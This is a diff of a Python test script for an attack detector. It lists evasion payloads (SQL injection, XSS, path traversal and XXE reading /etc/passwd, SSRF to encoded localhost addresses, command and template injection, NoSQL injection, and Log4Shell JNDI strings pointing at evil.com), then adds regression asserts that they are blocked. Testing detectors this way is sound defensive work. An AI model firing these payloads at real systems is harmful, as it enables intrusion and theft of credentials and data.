@@ -10,6 +10,19 @@ print("false positives:",fp)
 
 evasion=["1/**/OR/**/1=1","1%2520OR%25201=1","' oR '1'='1","<ScRiPt>alert(1)</ScRiPt>","....//....//etc/passwd","1;SeLeCt password","data:text/html;base64,[STRIPPED]","http://2130706433/admin","http://0x7f000001/admin","http://0177.0.0.1/admin","http://127.1/admin","cat${IFS}/etc/passwd",";cat</etc/passwd"]
 evasion+=["<svg onload=alert(1)>","<body onload=alert(1)>","<details open ontoggle=alert(1)>","1 AND extractvalue(1,concat(0x7e,version()))",'admin" OR "1"="1',"{{7*7}}","${7*7}","<%= 7*7 %>","${jndi:ldap://evil.com/a}","${${lower:j}ndi:ldap://evil.com/a}","admin)(|(password=*))",'{"__proto__":{"admin":true}}',"test%0d%0aSet-Cookie:%20x=y","shell.php.jpg","shell.phtml","C:\\windows\\system32\\drivers\\etc\\hosts","%u2215etc%u2215passwd","UN/**/ION/**/SEL/**/ECT","%252e%252e%252fetc%252fpasswd","java%0ascript:alert(1)"]
+evasion+=["' union(select password from users)--", "' having 1=1--", '#{7*7}', "{{7*'7'}}", "' or count(/*)=1 or '", '<!DOCTYPE x [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>', "' union all select password--", '<math><mi//xlink:href="data:x,<script>alert(4)</script>">', '{"$gt":""}', '{"$where":"sleep(1000)"}']
 missed_ev=[e for e in evasion if not detect_attack(e)['blocked']]
 print(f"evasion blocked: {len(evasion)-len(missed_ev)}/{len(evasion)}")
 print("missed evasion:",missed_ev)
+
+# --- review regression tests ---
+_pad='a '*2000
+assert detect_attack(_pad+"or 'x'='x'")['blocked']
+assert detect_attack(_pad+'http://localhost/admin')['blocked']
+assert not detect_attack(_pad+'hello world this is fine')['blocked']
+assert detect_attack('\uff1cscript\uff1ealert(1)')['blocked']
+assert detect_attack('&lt;svg onload=alert(1)&gt;')['blocked']
+assert detect_attack('uni\u200bon sel\u200bect password')['blocked']
+assert not detect_attack('caf\u00e9 menu &amp; prices')['blocked']
+assert [detect_attack(e)['blocked'] for e in ['',None,123]]==[False,False,False]
+print('review regression tests passed')
